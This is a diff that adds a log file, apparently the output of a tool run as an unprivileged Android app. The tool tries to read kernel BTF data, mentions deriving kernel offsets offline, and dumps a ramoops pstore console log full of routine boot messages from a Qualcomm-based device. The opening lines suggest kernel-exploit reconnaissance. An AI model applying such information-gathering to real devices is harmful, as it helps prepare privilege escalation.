@@ -1,0 +1,912 @@
+[-] BTF: open /sys/kernel/btf/vmlinux errno=13 (EACCES: SELinux denies untrusted_app read of sysfs_kernel_btf -- BTF is not reachable from userspace here; the offsets come from the offline vmlinux derivation instead)
+[-] pstore: /sys/fs/pstore/console-ramoops-0 -> 60202 bytes, dumping tail
+[-] PS| [    8.577899][  T245] bt541_ts[init_touch        : 1935] set other configuration
+[-] PS| [    8.583403][  T245] bt541_ts[init_touch        : 1981] successfully initialized
+[-] PS| [    8.583432][  T245] bt541_ts_device[bt541_ts_probe    : 4285] KEY_WAKEUP/KEY_SLEEP capability register finish
+[-] PS| [    8.583446][  T245] bt541_ts[bt541_ts_probe    : 4319] register zinitix_ts input device 
+[-] PS| [    8.583632][  T245] bt541_ts_device 1-0020: [touch]zinitix_ts_open()+1
+[-] PS| [    8.595609][    T8] bt541_ts_device[zinitix_check_dsi_panel_dt: 3944] zinitix_check_dsi_panel_dt: node handle successfully parsed !
+[-] PS| [    8.595649][    T8] bt541_ts_device[zinitix_check_dsi_panel_dt: 3950] zinitix_check_dsi_panel_dt: active panel selected !
+[-] PS| [    8.595657][    T8] bt541_ts_device[ts_active_panel_detect_work: 1102] active_panel success 0
+[-] PS| [    8.595667][    T8] bt541_ts_device[ts_active_panel_detect_work: 1118] bt541 register panel_event_notifier_register success
+[-] PS| [    9.025269][  T504] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [    9.373686][  T583] Error: adsprpc (4513): sscrpcd: fastrpc_get_info_from_dsp: could not obtain dsp information, err val -19
+[-] PS| [    9.857013][   T99] of_batterydata_get_best_profile: No battery data found
+[-] PS| [    9.857046][   T99] QCOM-STEPCHG: get_step_chg_jeita_setting_from_profile: Couldn't find profile
+[-] PS| [   10.334220][  T614] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [   10.977065][   T99] qcom,qpnp-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qpnp-smblite: pl_input_suspend channel unavailable, -19
+[-] PS| [   10.977095][   T99] qcom,qpnp-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qpnp-smblite: Failed to get channels, -19
+[-] PS| [   11.970283][  T553] vold: keystore2 Keystore generateKey returned service specific error: -67
+[-] PS| [   12.133137][  T553] vold: keystore2 Keystore earlyBootEnded returned service specific error: -68
+[-] PS| [   12.189141][  T561] logd: FrameworkListener: read() failed (Connection reset by peer)
+[-] PS| [   17.814662][  T142] QDL: msm_enable_dump_mode: enable = 0
+[-] PS| [   17.814695][  T142] QDL: set_download_mode: mode = 0
+[-] PS| [   17.826266][  T547] slatecom_dev:slatecom-rpmsg is not probed yet, waiting for it to be probed
+[-] PS| [   17.889243][  T601] ueventd: firmware: could not find firmware for regulatory.db
+[-] PS| [   17.889294][  T601] ueventd: firmware: attempted /etc/firmware/regulatory.db, open failed: No such file or directory
+[-] PS| [   17.889320][  T601] ueventd: firmware: attempted /odm/firmware/regulatory.db, open failed: No such file or directory
+[-] PS| [   18.401042][  T547] slatecom_dev:slatecom-rpmsg is not probed yet, waiting for it to be probed
+[-] PS| [   18.425654][   T65] spf_core_probe
+[-] PS| [   18.535975][   T23] bolero-codec soc:spf_core_platform:bolero-cdc: bolero_probe:num-macros property not found
+[-] PS| [   19.348764][  T990] slatecom_dev:slatecom_fw_load: Getting rproc handle
+[-] PS| [   19.382955][  T924] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   19.383429][  T924] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   19.383808][  T924] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   19.471872][  T916] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   20.032400][  T994] msm_vidc_v4l2 5a00000.qcom,vidc: Direct firmware load for venus_v6.mbn failed with error -2
+[-] PS| [   20.032434][  T994] msm_vidc_v4l2 5a00000.qcom,vidc: Falling back to sysfs fallback for: venus_v6.mbn
+[-] PS| [   20.073212][  T916] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   20.093287][  T562] type=1400 audit(1792320352.699:158): avc: denied { integrity } for comm="init" lockdown_reason="debugfs access" scontext=u:r:init:s0 tcontext=u:r:init:s0 tclass=lockdown permissive=0
+[-] PS| [   20.093569][  T562] type=1400 audit(1792320352.699:159): avc: denied { integrity } for comm="init" lockdown_reason="debugfs access" scontext=u:r:init:s0 tcontext=u:r:init:s0 tclass=lockdown permissive=0
+[-] PS| [   20.172627][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b00 failed with error -2
+[-] PS| [   20.172661][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b00
+[-] PS| [   20.193314][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b01 failed with error -2
+[-] PS| [   20.193347][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b01
+[-] PS| [   20.210707][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b02 failed with error -2
+[-] PS| [   20.210738][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b02
+[-] PS| [   20.230447][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b03 failed with error -2
+[-] PS| [   20.230480][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b03
+[-] PS| [   20.241178][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b04 failed with error -2
+[-] PS| [   20.241209][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b04
+[-] PS| [   20.273078][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b05 failed with error -2
+[-] PS| [   20.273110][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b05
+[-] PS| [   20.296076][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b06 failed with error -2
+[-] PS| [   20.296110][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b06
+[-] PS| [   20.353652][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b07 failed with error -2
+[-] PS| [   20.353683][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b07
+[-] PS| [   20.378167][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b08 failed with error -2
+[-] PS| [   20.378198][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b08
+[-] PS| [   20.395088][  T562] type=1400 audit(1792320353.003:160): avc: denied { write } for comm="ssr_setup" name="recovery" dev="sysfs" ino=55608 scontext=u:r:vendor_ssr_setup:s0 tcontext=u:object_r:sysfs:s0 tclass=file permissive=0
+[-] PS| [   20.409240][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b09 failed with error -2
+[-] PS| [   20.409271][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b09
+[-] PS| [   20.422296][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b10 failed with error -2
+[-] PS| [   20.422331][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b10
+[-] PS| [   20.433930][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b11 failed with error -2
+[-] PS| [   20.433960][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b11
+[-] PS| [   20.454750][ T1109] kgsl-3d 5900000.qcom,kgsl-3d0: Direct firmware load for a702_sqe.fw failed with error -2
+[-] PS| [   20.454783][ T1109] kgsl-3d 5900000.qcom,kgsl-3d0: Falling back to sysfs fallback for: a702_sqe.fw
+[-] PS| [   20.471185][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b12 failed with error -2
+[-] PS| [   20.471220][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b12
+[-] PS| [   20.496906][ T1109] kgsl-3d 5900000.qcom,kgsl-3d0: Direct firmware load for a702_zap.mdt failed with error -2
+[-] PS| [   20.496941][ T1109] kgsl-3d 5900000.qcom,kgsl-3d0: Falling back to sysfs fallback for: a702_zap.mdt
+[-] PS| [   20.532610][ T1109] kgsl-3d 5900000.qcom,kgsl-3d0: Direct firmware load for a702_zap.b02 failed with error -2
+[-] PS| [   20.532640][ T1109] kgsl-3d 5900000.qcom,kgsl-3d0: Falling back to sysfs fallback for: a702_zap.b02
+[-] PS| [   20.542917][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b13 failed with error -2
+[-] PS| [   20.542950][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b13
+[-] PS| [   20.574581][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b14 failed with error -2
+[-] PS| [   20.574612][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b14
+[-] PS| [   20.588430][ T1109] kgsl-3d 5900000.qcom,kgsl-3d0: Direct firmware load for a702_zap.b01 failed with error -2
+[-] PS| [   20.588461][ T1109] kgsl-3d 5900000.qcom,kgsl-3d0: Falling back to sysfs fallback for: a702_zap.b01
+[-] PS| [   20.599805][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b15 failed with error -2
+[-] PS| [   20.599838][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b15
+[-] PS| [   20.652027][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b16 failed with error -2
+[-] PS| [   20.652060][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b16
+[-] PS| [   20.658158][ T1054] remoteproc remoteproc1: Direct firmware load for modem.mdt failed with error -2
+[-] PS| [   20.658178][ T1054] remoteproc remoteproc1: Falling back to sysfs fallback for: modem.mdt
+[-] PS| [   20.684053][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b17 failed with error -2
+[-] PS| [   20.684069][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b17
+[-] PS| [   20.692055][  T916] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   20.698021][ T1054] qcom_q6v5_pas ab00000.remoteproc-adsp: failed to receive modem ssr before_powerup event. response result: 1
+[-] PS| [   20.698053][ T1054] qcom_q6v5_pas ab00000.remoteproc-adsp: Retrying legacy EVENT_REQ
+[-] PS| [   20.703868][ T1054] slatecom_dev:slatecom-rpmsg is not probed yet, waiting for it to be probed
+[-] PS| [   20.706194][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Direct firmware load for modem.b01 failed with error -2
+[-] PS| [   20.706228][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Falling back to sysfs fallback for: modem.b01
+[-] PS| [   20.717209][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b18 failed with error -2
+[-] PS| [   20.717240][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b18
+[-] PS| [   20.731641][  T562] type=1400 audit(1792320353.331:161): avc: denied { read } for comm="bootstat" name="persist.sys.boot.reason" dev="mmcblk0p24" ino=34 scontext=u:r:bootstat:s0 tcontext=u:object_r:unlabeled:s0 tclass=file permissive=0
+[-] PS| [   20.750635][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Direct firmware load for modem.b02 failed with error -2
+[-] PS| [   20.750677][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Falling back to sysfs fallback for: modem.b02
+[-] PS| [   20.754474][  T562] type=1400 audit(1792320353.351:162): avc: denied { unlink } for comm="bootstat" name="persist.sys.boot.reason" dev="mmcblk0p24" ino=34 scontext=u:r:bootstat:s0 tcontext=u:object_r:unlabeled:s0 tclass=file permissive=0
+[-] PS| [   20.770727][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Direct firmware load for modem.b03 failed with error -2
+[-] PS| [   20.770762][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Falling back to sysfs fallback for: modem.b03
+[-] PS| [   20.777132][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b19 failed with error -2
+[-] PS| [   20.777164][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b19
+[-] PS| [   20.820101][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Direct firmware load for modem.b04 failed with error -2
+[-] PS| [   20.820134][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Falling back to sysfs fallback for: modem.b04
+[-] PS| [   20.825666][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b20 failed with error -2
+[-] PS| [   20.825698][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b20
+[-] PS| [   20.845299][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Direct firmware load for modem.b05 failed with error -2
+[-] PS| [   20.845332][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Falling back to sysfs fallback for: modem.b05
+[-] PS| [   20.860540][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Direct firmware load for modem.b06 failed with error -2
+[-] PS| [   20.860572][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Falling back to sysfs fallback for: modem.b06
+[-] PS| [   20.872673][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b21 failed with error -2
+[-] PS| [   20.872706][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b21
+[-] PS| [   20.876365][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Direct firmware load for modem.b07 failed with error -2
+[-] PS| [   20.876405][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Falling back to sysfs fallback for: modem.b07
+[-] PS| [   20.909200][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b22 failed with error -2
+[-] PS| [   20.909231][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b22
+[-] PS| [   20.922792][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Direct firmware load for modem.b08 failed with error -2
+[-] PS| [   20.922823][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Falling back to sysfs fallback for: modem.b08
+[-] PS| [   20.934603][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b23 failed with error -2
+[-] PS| [   20.934636][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b23
+[-] PS| [   20.955154][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Direct firmware load for modem.b09 failed with error -2
+[-] PS| [   20.955188][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Falling back to sysfs fallback for: modem.b09
+[-] PS| [   20.979350][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b24 failed with error -2
+[-] PS| [   20.979387][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b24
+[-] PS| [   21.026940][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b25 failed with error -2
+[-] PS| [   21.026975][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b25
+[-] PS| [   21.054982][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b26 failed with error -2
+[-] PS| [   21.055022][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b26
+[-] PS| [   21.062052][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Direct firmware load for modem.b12 failed with error -2
+[-] PS| [   21.062087][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Falling back to sysfs fallback for: modem.b12
+[-] PS| [   21.093169][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Direct firmware load for modem.b13 failed with error -2
+[-] PS| [   21.093208][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Falling back to sysfs fallback for: modem.b13
+[-] PS| [   21.119652][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b27 failed with error -2
+[-] PS| [   21.119694][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b27
+[-] PS| [   21.182871][  T562] type=1400 audit(1792320353.791:163): avc: denied { read } for comm="storaged" path="/sys/kernel/debug/mmc0/mmc0:0001/ext_csd" dev="debugfs" ino=10996 scontext=u:r:storaged:s0 tcontext=u:object_r:debugfs_mmc:s0 tclass=file permissive=0
+[-] PS| [   21.189517][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Direct firmware load for modem.b14 failed with error -2
+[-] PS| [   21.189550][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Falling back to sysfs fallback for: modem.b14
+[-] PS| [   21.227002][  T562] type=1400 audit(1792320353.835:164): avc: denied { write } for comm="atrace" name="enable" dev="tracefs" ino=6040 scontext=u:r:atrace:s0 tcontext=u:object_r:debugfs_tracing_debug:s0 tclass=file permissive=0
+[-] PS| [   21.229529][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b28 failed with error -2
+[-] PS| [   21.229563][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b28
+[-] PS| [   21.257851][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Direct firmware load for modem.b15 failed with error -2
+[-] PS| [   21.257884][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Falling back to sysfs fallback for: modem.b15
+[-] PS| [   21.293463][  T916] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   21.294581][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b29 failed with error -2
+[-] PS| [   21.294611][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b29
+[-] PS| [   21.335414][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b30 failed with error -2
+[-] PS| [   21.335446][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b30
+[-] PS| [   21.362740][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Direct firmware load for modem.b17 failed with error -2
+[-] PS| [   21.362772][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Falling back to sysfs fallback for: modem.b17
+[-] PS| [   21.437176][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b31 failed with error -2
+[-] PS| [   21.437208][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b31
+[-] PS| [   21.513364][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Direct firmware load for modem.b18 failed with error -2
+[-] PS| [   21.513397][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Falling back to sysfs fallback for: modem.b18
+[-] PS| [   21.550134][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Direct firmware load for modem.b19 failed with error -2
+[-] PS| [   21.550166][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Falling back to sysfs fallback for: modem.b19
+[-] PS| [   21.577567][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Direct firmware load for slatefw.b32 failed with error -2
+[-] PS| [   21.577599][  T990] qcom-rproc-slate soc:qcom,rproc-slate: Falling back to sysfs fallback for: slatefw.b32
+[-] PS| [   21.598320][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Direct firmware load for modem.b20 failed with error -2
+[-] PS| [   21.598353][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Falling back to sysfs fallback for: modem.b20
+[-] PS| [   21.634618][  T990] qcom_q6v5_pas ab00000.remoteproc-adsp: failed to receive slatefw ssr before_powerup event. response result: 1
+[-] PS| [   21.634656][  T990] qcom_q6v5_pas ab00000.remoteproc-adsp: Retrying legacy EVENT_REQ
+[-] PS| [   21.673440][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Direct firmware load for modem.b21 failed with error -2
+[-] PS| [   21.673473][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Falling back to sysfs fallback for: modem.b21
+[-] PS| [   21.693376][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Direct firmware load for modem.b22 failed with error -2
+[-] PS| [   21.693408][ T1054] qcom_q6v5_pas 6080000.remoteproc-mss: Falling back to sysfs fallback for: modem.b22
+[-] PS| [   21.895882][  T916] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   22.037744][   T53] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   22.037986][   T53] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| [   22.038006][   T53] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| [   22.228965][  T925] dwc3 4e00000.dwc3: request 0000000000000000 was not queued to ep0out
+[-] PS| [   23.289528][   T53] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   23.289837][   T53] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| [   23.289854][   T53] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| [   23.625735][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 533 (/system/bin/servicemanager)
+[-] PS| [   24.314801][  T916] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   24.321990][   T23] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   24.607012][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 533 (/system/bin/servicemanager)
+[-] PS| [   24.920154][  T916] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   25.345269][   T52] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   25.525061][  T916] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   25.535575][   T53] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   25.535893][   T53] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| [   25.535911][   T53] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| [   26.126207][  T916] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   26.369329][   T52] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   26.521356][   T52] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   26.521740][   T52] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| [   26.521752][   T52] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| [   26.727633][  T916] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   26.776652][  T990] slate_start: Slate is booted up!! Mode: HOST
+[-] PS| [   26.777682][  T990] [slatecom_set_spi_state]: Need force resume
+[-] PS| [   26.777703][  T990] [slatecom_resume_l]: Slatecom in active state
+[-] PS| [   26.781974][ T1051] seb-rpmsg is not probed yet
+[-] PS| [   26.782057][ T1370] slatersb: slatersb_slateup_work: slatersb-rpmsg is not probed yet
+[-] PS| [   26.782295][  T261] slatecom_dev:slatecom-rpmsg is not probed yet
+[-] PS| [   26.783102][  T990] qcom_q6v5_pas ab00000.remoteproc-adsp: failed to receive slatefw ssr after_powerup event. response result: 1
+[-] PS| [   26.783131][  T990] qcom_q6v5_pas ab00000.remoteproc-adsp: Retrying legacy EVENT_REQ
+[-] PS| [   26.801689][ T1054] qcom_q6v5_pas ab00000.remoteproc-adsp: failed to receive modem ssr after_powerup event. response result: 1
+[-] PS| [   26.801721][ T1054] qcom_q6v5_pas ab00000.remoteproc-adsp: Retrying legacy EVENT_REQ
+[-] PS| [   26.802198][ T1054] slatecom_dev:slatecom-rpmsg is not probed yet, waiting for it to be probed
+[-] PS| [   26.804634][    C0] qrtr: Modem QMI Readiness RX cmd:0x2 node[0x0]
+[-] PS| [   26.837583][ T1458] [send_back_notification]: Slate status 0xf8000000
+[-] PS| [   26.838145][ T1458] slatecom: send_back_notification: Slate DSP UP
+[-] PS| [   26.838327][ T1458] slatecom: send_back_notification: Slate BT UP
+[-] PS| [   26.838363][ T1458] [send_back_notification]: Slate OEM prov. status 0x0
+[-] PS| [   26.906777][ T1404] qti_qmi_sensor:qmi_ts_request qmi NOT success for rf_cal ret:1
+[-] PS| [   26.906807][ T1404] qti_qmi_sensor:qmi_sensor_set_trips Sensor:rf_cal set high trip:2000 low trip:-2147483647 error1
+[-] PS| [   26.906821][ T1404] thermal thermal_zone20: Failed to set trips: 1
+[-] PS| [   27.052137][  T547] slate_mobvoi_rpc_rpmsg_probe start
+[-] PS| [   27.052213][  T547] slate_mobvoi_rpc_rpmsg_probe end
+[-] PS| [   27.187373][  T261] icnss2: Waiting for slate boot up notification, 0x800580
+[-] PS| [   27.553197][   T52] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   27.784648][  T990] [slatecom_set_spi_state]: state same as spi_state. Returning 0
+[-] PS| [   28.027285][  T451] tag mismatch entry->tag:1 tag:2
+[-] PS| [   28.068995][  T451] bt541_ts_device[zinitix_panel_notifier_cb: 4082] Screen on took ,pannel power on,allow_tn_enable_flag=0,last=255 now=2
+[-] PS| [   28.069317][   T10] bt541_ts_device 1-0020: bt541_ts_resume start 
+[-] PS| [   28.069346][   T10] bt541_ts_device 1-0020: bt541_ts_resume: already enabled
+[-] PS| [   28.609189][   T82] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   28.611407][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 533 (/system/bin/servicemanager)
+[-] PS| [   29.141447][ T1369] cc-codec soc:qcom,audio-cc-ipc-platform:qcom,cc-codec: ASoC: mux VAD_MUX has no paths
+[-] PS| [   29.142191][ T1369] cc-codec soc:qcom,audio-cc-ipc-platform:qcom,cc-codec: ASoC: mux DMIC2_MUX has no paths
+[-] PS| [   29.142237][ T1369] cc-codec soc:qcom,audio-cc-ipc-platform:qcom,cc-codec: ASoC: mux DMIC3_MUX has no paths
+[-] PS| [   29.142803][ T1369] cc-codec soc:qcom,audio-cc-ipc-platform:qcom,cc-codec: ASoC: mux I2S0_D1_L_MUX has no paths
+[-] PS| [   29.143014][ T1369] cc-codec soc:qcom,audio-cc-ipc-platform:qcom,cc-codec: ASoC: mux CDC_RX0_I2S1_D1_MUX has no paths
+[-] PS| [   29.143294][ T1369] cc-codec soc:qcom,audio-cc-ipc-platform:qcom,cc-codec: ASoC: unknown pin TX_WDMA0_CAP Capture
+[-] PS| [   29.143316][ T1369] cc-codec soc:qcom,audio-cc-ipc-platform:qcom,cc-codec: ASoC: unknown pin TX_WDMA1_CAP Capture
+[-] PS| [   29.143327][ T1369] cc-codec soc:qcom,audio-cc-ipc-platform:qcom,cc-codec: ASoC: unknown pin RX_WDMA2_CAP Capture
+[-] PS| [   29.143338][ T1369] cc-codec soc:qcom,audio-cc-ipc-platform:qcom,cc-codec: ASoC: unknown pin TX_RDMA0_PB Playback
+[-] PS| [   29.143348][ T1369] cc-codec soc:qcom,audio-cc-ipc-platform:qcom,cc-codec: ASoC: unknown pin RX_RDMA1_PB Playback
+[-] PS| [   29.143489][ T1369] msm_register_pm_qos_latency_controls: could not find component for lpass-cdc
+[-] PS| [   29.143520][ T1369] msm_register_pm_qos_latency_controls: could not find component for lpass-cdc
+[-] PS| [   29.143538][ T1369] msm_register_pm_qos_latency_controls: could not find component for lpass-cdc
+[-] PS| [   29.143553][ T1369] msm_register_pm_qos_latency_controls: could not find component for lpass-cdc
+[-] PS| [   29.143596][ T1369] msm_register_pm_qos_latency_controls: could not find component for lpass-cdc
+[-] PS| [   29.143631][ T1369] msm_register_pm_qos_latency_controls: could not find component for lpass-cdc
+[-] PS| [   29.612087][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 533 (/system/bin/servicemanager)
+[-] PS| [   29.633260][   T82] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   29.734398][  T916] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   29.949424][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 533 (/system/bin/servicemanager)
+[-] PS| [   29.953280][    T1] init: Control message: Could not find 'android.hardware.sensors@2.1::ISensors/default' for ctl.interface_start from pid: 534 (/system/bin/hwservicemanager)
+[-] PS| [   29.954895][    T1] init: Control message: Could not find 'android.hardware.sensors@2.1::ISensors/default' for ctl.interface_start from pid: 534 (/system/bin/hwservicemanager)
+[-] PS| [   30.335670][  T916] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
